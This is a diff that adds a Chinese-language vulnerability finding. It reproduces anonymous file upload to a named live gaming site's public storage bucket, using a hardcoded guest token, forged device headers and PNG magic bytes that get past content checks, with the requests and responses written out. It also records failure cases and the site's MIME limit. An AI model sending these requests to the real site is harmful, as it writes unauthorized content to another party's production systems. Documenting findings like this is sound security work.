@@ -1,0 +1,67 @@
+# 前置
+- 目标为 WG-lobby / hall 系大厅，业务后端可达（本次 www.qitian.me），前端域名另设（qtyl001.com），siteCode=1169。
+- 无需账号 / Cookie / 注册。游客 staticToken 硬编码在前端 bundle（如 /assets/theme-0/chunk-closure-startup.f5gver4-.js 的 staticToken 字段），也可由步骤 1 接口匿名返回。
+- 执行机有 HTTP 代理时必须 --noproxy '*' 或 requests(trust_env=False)，否则代理页会造成假阴性。
+
+# 步骤 1：匿名取游客 token（证明无身份）
+curl -sS --noproxy '*' \
+  'https://www.qitian.me/hall/api/gohal/getSysInfo?siteCode=1169&currency=USDT&language=en&platformType=5&osType=4' \
+  -H 'sitecode: 1169' -H 'domain: qitian.me'
+=> 200 {"code":1,"msg":"返回成功","data":{"token":"<GUEST_STATIC_TOKEN>", ...}}
+判据：全程无 Cookie / 无 Authorization 仍返回 token。
+
+# 步骤 2：匿名 multipart 上传（写入生产 OSS 桶）
+POST /hall/api/backstage/upload HTTP/1.1
+Host: www.qitian.me
+Token: <GUEST_STATIC_TOKEN>
+Device: <任意 UUID v4；服务端不校验真实性>
+Sitecode: 1169
+X-Device: 1-1
+Domain: qtyl001.com
+Upload-Business-Id: publicityPlaza        # claim 业务同样可用
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="uploadfile"; filename="ev.svgz"
+Content-Type: application/octet-stream
+
+<8 字节 PNG 魔数 89 50 4E 47 0D 0A 1A 0A 后接任意字节>
+------X--
+
+=> 200 {"code":1,"msg":"返回成功","time":1794339124,
+        "data":{"url":"{$WG_BUCKET_SITE$}/publicityplaza/upload/493558327_20261111033204.530.svgz"}}
+
+说明：唯一内容门槛是「扩展名白名单 + 图片魔数嗅探」，不做解码/重编码；落地 Content-Type 固定
+binary/octet-stream。data.url 里的 {$WG_BUCKET_SITE$} 是站点侧模板占位，回读时替换为前端域名或桶自定义域。
+
+# 步骤 3：匿名回读（同一 key 三宿主一致）
+GET /publicityplaza/upload/493558327_20261111033204.530.svgz HTTP/1.1
+Host: qtyl001.com
+=> 200, Content-Length: 211, Content-Type: binary/octet-stream,
+   X-Oss-Request-Id: 6AF2…, md5 82a4f4c4b2283a49634c617cab3f94c7（与上传件一致）
+
+同 key 在 web-al-oss-1169.scf777.net、nllj2m-1169-ppp.oss-accelerate.aliyuncs.com 也是 200、字节一致。
+
+# 步骤 4：边界判定（为什么定级 low，不是 HTML 托管）
+GET /publicityplaza/upload/493558327_20261111033204.530.svgz?response-content-type=text/html HTTP/1.1
+Host: qtyl001.com
+=> 400 application/xml
+   <Error><Code>InvalidRequest</Code>
+   <Message>Can not override response header for an anonymous user</Message>…
+   x-oss-ec: 0017-00000901
+=> 匿名者无法把对象 MIME 改成 text/html，不能直接托管道渲染页面。
+
+# 对照与常见失败
+- 带 Token 但缺 Device（或 getSysInfo query 缺 currency/language/platformType/osType）=> 200 {"err_code":410099}
+- 随机 UUID 当 Token => 同样 410099（说明服务端确实校验这枚静态游客 token）
+- 内容无图片魔数（纯 gzip / SVG / HTML）=> 416 {"errorCode":4112416}
+- 浏览器打开即下载、不解析 SVG：serving 恒 octet-stream（同接口 .svgz+gzip-SVG iframe 路线已在负面条目 #812 证否）
+
+# 影响
+未认证者可向站点生产存储投放任意二进制内容，消耗存储/流量，并以官方域名托管内容；
+因 MIME 不可改写，暂不能直接投递 text/html，定级 low（非预期写入 + 公开托管）。
+
+# 与已有条目的关系
+- 同站点另一写入面 /hall/api/finance/upload/presigned/urls（条目 #3）：换 OSS 预签名 PUT，落私桶、只写不可读、
+  objectKey 服务端按 uid+hash 确定性生成——与本条目的公开可读桶是两个不同面。
+- 本接口的「.svgz + gzip-SVG 包 iframe」利用路线已证否（条目 #812），本条是其「匿名写入面成立」的正向记录。
